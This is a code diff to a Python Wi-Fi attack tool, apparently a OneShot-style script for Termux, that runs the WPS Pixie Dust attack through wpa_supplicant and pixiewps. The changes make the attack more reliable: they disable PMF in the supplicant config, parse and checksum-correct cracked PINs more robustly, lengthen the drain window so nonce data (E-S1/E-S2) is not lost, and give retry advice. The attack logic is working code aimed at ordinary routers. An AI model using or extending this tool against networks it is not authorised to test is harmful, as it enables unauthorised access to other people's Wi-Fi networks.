@@ -180,28 +180,64 @@ def _strip_ansi(s: str) -> str:
 def _clean_output(text: str) -> str:
     """Normalize subprocess output to safe ASCII-compatible text.
 
-    Replaces em/en dashes and other common Unicode punctuation with plain
-    ASCII equivalents so the output renders correctly on any terminal,
-    including Android Termux and non-UTF-8 locales.  Also attempts to
-    fix common UTF-8 mojibake (e.g. the 'â€"' sequence for em-dash that
-    appears when a UTF-8 string is wrongly interpreted as Latin-1).
+    Strips all common Unicode mojibake sequences that appear when UTF-8
+    bytes are misread as Windows-1252 (cp1252) or ISO-8859-1 (Latin-1),
+    then normalises any remaining Unicode punctuation to plain ASCII.
+    This covers the 'â€"', 'â€¦', 'â€™' etc. garbage that shows up on
+    Android Termux, Windows terminals, and any non-UTF-8 locale.
     """
     if not text:
         return text
-    # Fix the classic UTF-8-read-as-Latin-1 mojibake for em dash
-    text = text.replace('\xe2\x80\x94', '--')
-    # Normalize Unicode punctuation to safe ASCII
+
+    # ── Windows-1252 (cp1252) mojibake ──────────────────────────────────────
+    # Produced when a UTF-8 stream is decoded as cp1252 (very common on
+    # Android/Termux and Windows).  Each 3-byte UTF-8 sequence E2 80 XX
+    # maps to â (E2→U+00E2) + € (80→U+20AC) + <cp1252[XX]>.
+    # fmt: off
     text = (text
-            .replace('\u2014', '--')   # em dash
-            .replace('\u2013', '-')    # en dash
-            .replace('\u2019', "'")    # right single quote
-            .replace('\u2018', "'")    # left single quote
-            .replace('\u201c', '"')    # left double quote
-            .replace('\u201d', '"')    # right double quote
-            .replace('\u2026', '...')  # ellipsis
-            .replace('\u00e2\u0080\u0094', '--'))  # mojibake sequence
-    # Final safety: replace any remaining non-ASCII that can't be encoded
-    # as UTF-8 with '?' so the line still prints cleanly.
+        .replace('\u00e2\u20ac\u201d', '--')   # em dash  â€"  E2 80 94
+        .replace('\u00e2\u20ac\u201c', '-')    # en dash  â€"  E2 80 93
+        .replace('\u00e2\u20ac\u00a6', '...')  # ellipsis â€¦  E2 80 A6
+        .replace('\u00e2\u20ac\u2122', "'")    # rsquo    â€™  E2 80 99
+        .replace('\u00e2\u20ac\u02dc', "'")    # lsquo    â€˜  E2 80 98
+        .replace('\u00e2\u20ac\u0153', '"')    # ldquo    â€œ  E2 80 9C
+        .replace('\u00e2\u20ac\u2022', '*')    # bullet   â€¢  E2 80 A2
+        .replace('\u00e2\u20ac\u201a', ',')    # low-9    â€š  E2 80 82
+        .replace('\u00e2\u20ac\u201e', '"')    # low-9 d  â€ž  E2 80 9E
+        .replace('\u00e2\u20ac\u2013', '-')    # alt en   â€"  variant
+        .replace('\u00e2\u20ac\u2014', '--')   # alt em   â€"  variant
+    )
+    # fmt: on
+
+    # ── Latin-1 (ISO-8859-1) mojibake ───────────────────────────────────────
+    # Produced when a UTF-8 stream is decoded as raw Latin-1.  The high bytes
+    # 0x80-0x9F become C1 control characters (U+0080-U+009F).
+    text = (text
+        .replace('\u00e2\u0080\u0094', '--')   # em dash   E2 80 94
+        .replace('\u00e2\u0080\u0093', '-')    # en dash   E2 80 93
+        .replace('\u00e2\u0080\u00a6', '...')  # ellipsis  E2 80 A6
+        .replace('\u00e2\u0080\u0099', "'")    # rsquo     E2 80 99
+        .replace('\u00e2\u0080\u0098', "'")    # lsquo     E2 80 98
+        .replace('\u00e2\u0080\u009d', '"')    # rdquo     E2 80 9D
+        .replace('\u00e2\u0080\u009c', '"')    # ldquo     E2 80 9C
+        .replace('\u00e2\u0080\u00a2', '*')    # bullet    E2 80 A2
+    )
+
+    # ── Remaining Unicode punctuation → plain ASCII ──────────────────────────
+    text = (text
+            .replace('\u2014', '--')    # em dash
+            .replace('\u2013', '-')     # en dash
+            .replace('\u2019', "'")     # right single quote
+            .replace('\u2018', "'")     # left single quote
+            .replace('\u201c', '"')     # left double quote
+            .replace('\u201d', '"')     # right double quote
+            .replace('\u2026', '...')   # ellipsis
+            .replace('\u2022', '*')     # bullet
+            .replace('\u00b7', '.')     # middle dot
+            .replace('\u00e2\u0080\u0094', '--')  # catch-all duplicate guard
+    )
+
+    # ── Final safety: ensure result is UTF-8 clean ──────────────────────────
     try:
         text.encode('utf-8')
     except (UnicodeEncodeError, UnicodeDecodeError):
@@ -4547,7 +4583,10 @@ class Companion:
                 'update_config=1\n'
                 'ap_scan=1\n'
                 'fast_reauth=0\n'
-                'eapol_version=1\n'.format(self.tempdir))
+                'eapol_version=1\n'
+                'pmf=0\n'
+                'bgscan=""\n'
+                'passive_scan=0\n'.format(self.tempdir))
             self.tempconf = temp.name
         self.wpas_ctrl_path = f"{self.tempdir}/{interface}"
         self.__init_wpa_supplicant()
@@ -4670,7 +4709,10 @@ class Companion:
                         'update_config=1\n'
                         'ap_scan=1\n'
                         'fast_reauth=0\n'
-                        'eapol_version=1\n'.format(self.tempdir))
+                        'eapol_version=1\n'
+                        'pmf=0\n'
+                        'bgscan=""\n'
+                        'passive_scan=0\n'.format(self.tempdir))
             # Brief pause so the driver releases netlink resources
             time.sleep(0.6)
             self.__init_wpa_supplicant()
@@ -5045,23 +5087,48 @@ class Companion:
                   [+] WPS PIN found: 12345670
                   WPS pin found: 12345670
                   PIN: 12345670
+                  [*] PIN: 12345670
                 Returns the raw digit string, or None if not found.
                 """
                 sl = ln.lower()
                 # All known variants contain 'pin' followed by a colon somewhere
                 if 'pin' not in sl:
                     return None
+                # Explicit not-found guard: never extract a pin from failure lines
+                _fail_phrases = ('not found', 'no pin', 'failed', 'unable', 'error')
+                if any(p in sl for p in _fail_phrases):
+                    return None
                 # Try splitting on the last colon (most reliable across formats)
-                candidate = ln.split(':')[-1].strip()
-                _bad = {'<empty>', '', 'none', 'not found', 'n/a'}
+                parts = ln.split(':')
+                if len(parts) < 2:
+                    return None
+                candidate = parts[-1].strip()
+                # Strip any trailing commentary after the PIN digits
+                candidate = re.split(r'[\s\-\(#]', candidate)[0].strip()
+                _bad = {'<empty>', '', 'none', 'not found', 'n/a', 'null'}
                 if candidate.lower() in _bad:
                     return "''"   # empty-PIN sentinel used by some APs
                 # Accept 4, 7 or 8 digit strings (pixiewps may emit either)
-                if re.match(r'^\d{4}$|^\d{7,8}$', candidate):
-                    # Normalise to 8 digits for 7-digit candidates
-                    if len(candidate) == 7:
-                        candidate = candidate + str(WPSpin.checksum(int(candidate)))
+                if re.match(r'^\d{4}$', candidate):
                     return candidate
+                if re.match(r'^\d{7}$', candidate):
+                    # Normalise 7-digit to 8-digit with WPS checksum
+                    return candidate + str(WPSpin.checksum(int(candidate)))
+                if re.match(r'^\d{8}$', candidate):
+                    # Verify/fix the checksum digit to avoid bad PINs
+                    body = int(candidate[:7])
+                    cs   = WPSpin.checksum(body)
+                    if int(candidate[7]) != cs:
+                        candidate = candidate[:7] + str(cs)
+                    return candidate
+                # Fallback: scan the whole line for any 8-digit run
+                m = re.search(r'\b(\d{8})\b', ln)
+                if m:
+                    raw = m.group(1)
+                    body = int(raw[:7])
+                    cs   = WPSpin.checksum(body)
+                    fixed = raw[:7] + str(cs)
+                    return fixed
                 return None
 
             for raw_ln in r.stdout.splitlines():
@@ -5071,36 +5138,52 @@ class Companion:
                 sl = ln.lower()
                 if 'might' in sl and 'vulnerable' in sl:
                     might = True
-                    print(f'{warn} pixiewps: AP may be vulnerable -- retry with --force (-F flag)')
-                elif 'wps pin not found' in sl or 'pin not found' in sl:
-                    print(f'{info} pixiewps: WPS PIN not found for this mode')
-                elif ('[+]' in ln and ('wps pin' in sl or 'pin found' in sl)):
+                    print(f'{warn} pixiewps: AP may be vulnerable -- retry with --force (-F)')
+                elif ('wps pin not found' in sl or 'pin not found' in sl
+                      or 'no wps pin' in sl):
+                    print(f'{info} pixiewps: PIN not found in this mode -- trying next...')
+                elif ('[+]' in ln or '[*]' in ln) and ('wps pin' in sl or 'pin found' in sl or 'pin:' in sl):
                     print(f'{ok} {ln.strip()}')
                     if pin is None:
                         pin = _extract_pin_from_line(ln)
-                elif ('wps pin' in sl or 'pin found' in sl) and ':' in ln:
-                    # Some pixiewps builds omit the [+] prefix
+                elif ('wps pin' in sl or 'pin found' in sl or 'pin:' in sl) and ':' in ln:
+                    # Some pixiewps builds omit the [+]/[*] prefix
                     if pin is None:
                         _p = _extract_pin_from_line(ln)
                         if _p:
                             pin = _p
-                            print(f'{ok} {ln.strip()}')
-                elif ln.strip().startswith('['):
+                            print(f'{ok} PIN found: {ln.strip()}')
+                        else:
+                            print(f'    {ln.strip()}')
+                    else:
+                        print(f'    {ln.strip()}')
+                elif ln.strip().startswith(('[', '-', '*', '!')):
                     print(f'    {ln.strip()}')
-                else:
+                elif ln.strip():
                     print(f'    {ln.strip()}')
 
-            # Fallback: re-scan raw output once more with looser criteria
-            # in case the line was filtered or formatted unexpectedly
+            # Fallback: re-scan raw output once more with looser regex
+            # in case the line was formatted/truncated unexpectedly.
             if pin is None:
                 for raw_ln in r.stdout.splitlines():
                     ln = _clean_output(raw_ln.rstrip())
                     sl = ln.lower()
-                    if ('pin' in sl and ':' in ln
-                            and ('[+]' in ln or 'found' in sl or 'wps pin' in sl)):
+                    # Skip explicit failure lines
+                    if 'not found' in sl or 'no pin' in sl:
+                        continue
+                    if 'pin' in sl and ':' in ln:
                         _p = _extract_pin_from_line(ln)
-                        if _p:
+                        if _p and _p != "''":
                             pin = _p
+                            break
+                    # Last resort: any 8-digit run in output lines that mention 'pin'
+                    if 'pin' in sl:
+                        _m8 = re.search(r'\b(\d{8})\b', ln)
+                        if _m8:
+                            _raw8 = _m8.group(1)
+                            _body = int(_raw8[:7])
+                            _cs   = WPSpin.checksum(_body)
+                            pin = _raw8[:7] + str(_cs)
                             break
 
             return pin, might
@@ -5199,9 +5282,10 @@ class Companion:
                     print(f'{ok} Cracked with WPS 2.0 mode ({label})!')
                     return pin
 
-        print(f'\n{warn} Pixiewps exhausted all modes without finding the PIN.')
-        print(f'{info} This AP may use a strong/non-vulnerable RNG, or the nonce data is stale.')
+        print(f'\n{warn} Pixie Dust: no PIN found after trying all modes.')
+        print(f'{info} This AP may not be vulnerable to Pixie Dust, or the nonce data is stale.')
         print(f'{info} Re-run with -K to collect a fresh WPS handshake and try again.')
+        print(f'{info} If signal is weak, move closer and retry.')
         best_cmd = self.pixie_creds.get_pixie_cmd(full_range=True)
         print(f'{info} Manual retry command:\n    {best_cmd}')
         return False
@@ -5495,14 +5579,15 @@ class Companion:
                 break
             elif self.connection_status.status in ('WSC_NACK', 'WPS_FAIL'):
                 if pixiemode:
-                    # Drain remaining wpa_supplicant output for 150 ms.
+                    # Drain remaining wpa_supplicant output for up to 1.5 s.
                     # wpa_supplicant queues output lines — when we see the NACK
                     # or WPS-FAIL event, E-S1/E-S2 (and other late fields) may
                     # still be sitting in the stdout pipe waiting to be read.
-                    # Reading them here ensures no crypto field is ever lost.
-                    _drain_end = time.time() + 0.50
+                    # A generous window (1.5 s) ensures no crypto field is lost,
+                    # especially on slow Android/Termux kernels and busy channels.
+                    _drain_end = time.time() + 1.50
                     while time.time() < _drain_end:
-                        _dr, _, _ = _select.select([self.wpas.stdout], [], [], 0.05)
+                        _dr, _, _ = _select.select([self.wpas.stdout], [], [], 0.10)
                         if _dr:
                             self.__handle_wpas(pixiemode=True,
                                                pbc_mode=False,
